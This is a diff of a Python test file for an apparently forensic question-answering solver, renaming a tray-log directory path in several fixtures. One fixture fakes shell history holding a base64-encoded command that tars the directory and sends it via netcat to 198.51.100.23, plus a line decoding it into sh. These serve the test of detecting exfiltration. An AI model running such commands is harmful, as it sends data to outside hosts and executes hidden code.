@@ -190,9 +190,9 @@ open(d + "/batches/b.csv", "w").write("x\n")
 fa.folders_in = lambda q: [d + "/batches"]
 fa.xattr_values = lambda p: {"memo": "tray 9 seedlings watered with saltwater on remote instruction"} if p.endswith("b.csv") else {}
 eq("xattr sentence -> word", ("s_xattr", ["saltwater"]), solve(
-    "Seedlings were watered with something other than rainwater, says a memo kept as an extended attribute (user namespace) on a tray log under /srv/glasshouse/trays. With what?"))
+    "Seedlings were watered with something other than rainwater, says a memo kept as an extended attribute (user namespace) on a tray log under /srv/potting-shed/trays. With what?"))
 eq("xattr full note", ("s_xattr", ["tray 9 seedlings watered with saltwater on remote instruction"]), solve(
-    "What does the memo kept in an extended attribute of a tray log in /srv/glasshouse/trays say?"))
+    "What does the memo kept in an extended attribute of a tray log in /srv/potting-shed/trays say?"))
 fa.xattr_values, fa.folders_in = real_x, real_f
 
 # --- syslog message by tag
@@ -207,8 +207,8 @@ restore()
 
 # --- base64 command in a user's history
 real_h = fa.history_lines
-cmd = base64.b64encode(b"tar czf - /srv/glasshouse/trays | nc 198.51.100.23 9001").decode()
-fa.history_lines = lambda: [("/home/fen/.sh_history", "ls /srv/glasshouse/trays"),
+cmd = base64.b64encode(b"tar czf - /srv/potting-shed/trays | nc 198.51.100.23 9001").decode()
+fa.history_lines = lambda: [("/home/fen/.sh_history", "ls /srv/potting-shed/trays"),
                             ("/home/fen/.sh_history", f"echo '{cmd}' | b64decode -r | sh"),
                             ("/home/other/.sh_history", "echo " + base64.b64encode(b"ping 203.0.113.1").decode())]
 eq("history base64 ip", ("s_history_b64_ip", ["198.51.100.23"]), solve(
